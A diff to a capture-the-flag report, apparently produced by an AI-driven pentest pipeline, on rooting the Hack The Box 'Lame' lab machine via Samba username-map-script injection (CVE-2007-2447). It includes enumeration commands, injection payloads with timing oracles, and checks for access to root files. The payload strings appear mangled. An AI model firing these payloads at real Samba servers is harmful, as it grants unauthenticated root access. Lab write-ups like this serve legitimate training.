@@ -9,8 +9,47 @@
 
 ## Captured
 
-- Blob run `20261126T024001Z-8b01caa6` — 132 blobs referencing `10.129.137.112`
-- ArTeX task `7`; collector `dropped=0` for the run
+- Collector LLM run `20261126T024001Z-8b01caa6` — 132 blobs referencing `10.129.137.112`.
+- ArTeX task `7`; local task DB status `done`; collector `dropped=0` recorded for the run.
 - Findings:
 
-  - **critical** — Unauthenticated root command execution on Samba 3.0.20 (HTB Lame) via username map script injection (CVE-2007-2447); arbitrary commands ran as root an
+  - **critical** — Unauthenticated root command execution on Samba 3.0.20 (HTB Lame) via username map script injection (CVE-2007-2447); arbitrary commands ran as root and both … (finding #14, `remote command execution / OS command injection (CVE-2007-2447)`)
+
+## Evidence-backed expansion
+
+### Enumeration
+
+- Asset: 10.129.137.112 (HTB "Lame"), Samba smbd on TCP/139 and TCP/445, workgroup WORKGROUP, version string Samba smbd 3.0.20-Debian. (finding #14)
+- Interface: SMB1 (NT LM 0.12 dialect) SessionSetupAndX — the AccountName (username) field only; no valid credentials or authenticated session required. (finding #14)
+- Vulnerability class: CVE-2007-2447 (Samba username map script command injection). Affects Samba 3.0.0–3.0.25rc3 when username map script (or the equivalent pre-3.0.23 username map script processing) is enabled; this host is exactly 3.0.20-Debian. (finding #14)
+- Other open services on the host (vsftpd 2.3.4:21, OpenSSH 4.7p1:22, distccd 3632) are out of scope of this finding. (finding #14)
+
+### Attack path
+
+Listed by local ARTEX finding id; each recorded finding supplies its own enumeration scope, path, and reproduction detail.
+
+**Finding #14 (critical, `remote command execution / OS command injection (CVE-2007-2447)`) — Unauthenticated root command execution on Samba 3.0.20 (HTB Lame) via username map script injection (CVE-2007-2447); arbitrary commands ran as root and both flags were exfiltrated …**
+- **Attack path:** The SMB service on 10.129.137.112 (Samba 3.0.20-Debian, ports 139/445 TCP) is configured with username map script, so the single-quote/backtick metacharacters in the SMB1 SessionSetupAndX account name are passed to a shell by smbd. Sending the username "/=\<cmd>\" executes an arbitrary shell command as root without any credentials. This was used live to prove command execution by timing oracle, prove root context, and read both target flags through a guest SMB share configured via the same injection.
+- **Reproduction / commands:** (1) Confirm the vulnerable service: nmap -n -Pn -sV -p139,445 10.129.137.112 → Samba smbd 3.X - 4.X (workgroup: WORKGROUP) on both ports. (2) Baseline timing with a non-injecting username: python3 inj.py 'nosuchuser' → STATUS_LOGON_FAILURE in ~0.6 s. (3) Inject a timing payload: python3 inj.py '"/=\sleep 8\"' → still STATUS_LOGON_FAILURE, but the connection takes ~16.6 s (twice 8 s), proving the shell command ran. (4) Prove root context with blind oracles: python3 inj.py '"/=\[ -r /root/root.txt ] && sleep 6\"' → ~12.7 s; python3 inj.py '"/=\[ -w /etc/passwd ] && sleep 6\"' → ~12.7 s. Both delays mean the condition held.
+
+### Privilege escalation
+
+- **Single recorded finding covers access and escalation (finding #14):** Sending the username "/=\<cmd>\" executes an arbitrary shell command as root without any credentials.
+  - Impact/outcome detail: This was used live to prove command execution by timing oracle, prove root context, and read both target flags through a guest SMB share configured via the same injection.
+
+### Outcome
+
+- Queue state `solved`; retired `true` (`notes/queue.json`, id 1).
+- Saved note metadata: user flag present (accepted); root flag present (accepted). Raw flag values remain in `flags.txt`.
+- Local ARTEX task DB: `tasks.id=7` has status `done`, completed `2026-11-26T06:50:27.478876+00:00`.
+- Findings recorded for this task: 1 (finding IDs #14).
+- Measured impact recorded in finding reports: #14: All figures below were produced live against 10.129.137.112 (proof basis: executed-live; no lab simulation): 3 of 3 blind oracles returned the root-consistent result: baseline (non-injecting username nosuchuser): SMB logon failure in 0.630 s sleep 8 in username: logon failure …
+
+### Source references
+
+- Queue entry: `notes/queue.json` (id 1, slug `lame-1`, state `solved`, retired `true`).
+- Task record: `data/tasks/7/` (20 files; task name `HTB Lame (10.129.137.112)`).
+- Local ARTEX task DB findings: #14.
+- Captured transcripts: `data/transcripts/conv-15.jsonl`, `data/transcripts/exp7-planner.jsonl`, `data/transcripts/exp7-worker-i126.jsonl`, `data/transcripts/exp7-worker-i131.jsonl`.
+- Collector LLM blobs: run `20261126T024001Z-8b01caa6` — 132 blobs referencing `10.129.137.112`.
+- Historical ARTEX run log: `.work/logs/box-1.log` (main checkout).
